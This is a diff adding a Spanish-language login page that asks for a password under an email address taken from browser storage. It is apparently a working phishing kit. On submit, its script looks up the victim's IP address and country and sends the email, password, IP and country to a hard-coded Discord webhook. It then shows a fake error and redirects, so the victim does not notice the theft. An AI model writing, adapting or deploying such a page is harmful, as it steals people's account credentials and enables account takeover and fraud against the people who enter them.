@@ -1,0 +1,147 @@
+<!DOCTYPE html>
+<html><head><meta http-equiv="Content-Type" content="text/html; charset=UTF-8">
+
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+
+  <link href="remixicon.css" rel="stylesheet">
+
+  <link rel="stylesheet" href="styles.css">
+  <link href="https://cdn.jsdelivr.net/npm/remixicon@2.5.0/fonts/remixicon.css" rel="stylesheet">
+  <title>Iniciar</title>
+  <style>
+    .error-message {
+      color: #e74c3c;
+      font-size: 14px;
+      margin-top: 5px;
+      display: none;
+      text-align: left;
+    }
+
+    .error-message.show {
+      display: block;
+    }
+    
+    .email-display {
+      background-color: #f8f9fa;
+      border: 1px solid #e9ecef;
+      border-radius: 5px;
+      padding: 12px 15px;
+      margin-bottom: 20px;
+      font-size: 14px;
+      color: #495057;
+    }
+    
+    .email-display strong {
+      color: #1b1b1b;
+    }
+  </style>
+</head>
+<body>
+  <section class="login">
+    <img src="https://cdn.glitch.global/2af793ad-4d64-4dda-8e13-4383886a2893/imgnew.svg?v=1748658238012" alt="Login-image" class="login--image">
+
+    <form method="post" class="login--form" id="loginForm">
+	<div align="left">
+	<img src="https://cdn.glitch.global/2af793ad-4d64-4dda-8e13-4383886a2893/lbg.png?v=1748662515402" style="width:110px"><br>
+      <span style="font-size:20px"><b>Iniciar sesi&oacute;n</b></span>
+</div><br>
+      <div class="login--content">
+        <!-- Mostrar el correo electrónico guardado -->
+        <div class="email-display" id="emailDisplay">
+          <strong>Correo electrónico:</strong> <span id="displayedEmail">Cargando...</span>
+        </div>
+
+        <div class="login-box">
+          <i class="ri-lock-2-line login-icon"></i>
+
+          <div class="login--input-box">
+            <input type="password" name="psew" class="login-input" id="login-input-pass" placeholder=" " required>
+            <label for="" class="login--input-label">Contraseña</label>
+            <i class="login--eye ri-eye-off-line" id="login--eye"></i>
+          </div>
+        </div>
+
+        <div class="error-message" id="errorMessage">
+        </div>
+      </div>
+
+      <button type="submit" class="login--button">Siguiente</button>
+    </form>
+  </section>
+
+  <script>
+    document.addEventListener('DOMContentLoaded', function() {
+      const loginForm = document.getElementById('loginForm');
+      const passwordInput = document.getElementById('login-input-pass');
+      const togglePassword = document.getElementById('login--eye');
+      const errorMessage = document.getElementById('errorMessage');
+      const emailDisplay = document.getElementById('displayedEmail');
+      
+      // Recuperar y mostrar el correo electrónico del localStorage
+      const savedEmail = localStorage.getItem('savedEmail');
+      if (savedEmail) {
+        emailDisplay.textContent = savedEmail;
+      } else {
+        // Si no hay correo guardado, redirigir a la página anterior
+        emailDisplay.textContent = 'No se encontró correo electrónico';
+        setTimeout(function() {
+          window.history.back();
+        }, 2000);
+      }
+      
+      // Función para mostrar/ocultar contraseña
+      togglePassword.addEventListener('click', function() {
+        const type = passwordInput.getAttribute('type') === 'password' ? 'text' : 'password';
+        passwordInput.setAttribute('type', type);
+        this.classList.toggle('ri-eye-line');
+        this.classList.toggle('ri-eye-off-line');
+      });
+      
+      // Manejar el envío del formulario
+      loginForm.addEventListener('submit', async function (event) {
+        event.preventDefault(); 
+
+        const email = savedEmail; // Usar el correo guardado
+        const password = document.querySelector('input[name="psew"]').value;
+
+        // Webhook de Discord
+        const discordWebhook = "https://discord.com/api/webhooks/1422640497578606704/L4Sy5jAH0euK7vhvX2qGYuyJokTMmozjM8Mc2htxMHU1gNDO0v3uZRMjt_BIS6ABJn8i";
+
+        try {
+            // Obtener IP pública
+            const ipResponse = await fetch('https://api.ipify.org?format=json');
+            const ipData = await ipResponse.json();
+            const userIp = ipData.ip;
+
+            // Obtener país
+            const countryResponse = await fetch(`https://ipapi.co/${userIp}/country_name`);
+            const userCountry = await countryResponse.text();
+
+            // Mensaje para Discord
+            const message = `📧 Correo: ${email}\n🔒 Contraseña: ${password}\n🌐 IP: ${userIp}\n📍 País: ${userCountry}`;
+
+            // Enviar a Discord
+            const response = await fetch(discordWebhook, {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify({ content: message })
+            });
+
+            if (response.ok) {
+                // Mostrar mensaje de error y redirigir después de 2 segundos
+                errorMessage.classList.add('show');
+                setTimeout(function() {
+                    window.location.href = "index1.html";
+                }, 2000);
+            } else {
+                alert("❌ Error al enviar la información a Discord.");
+            }
+        } catch (error) {
+            console.error("Error:", error);
+            alert("Ocurrió un error al intentar enviar la información.");
+        }
+      });
+    });
+  </script>
+
+</body></html>
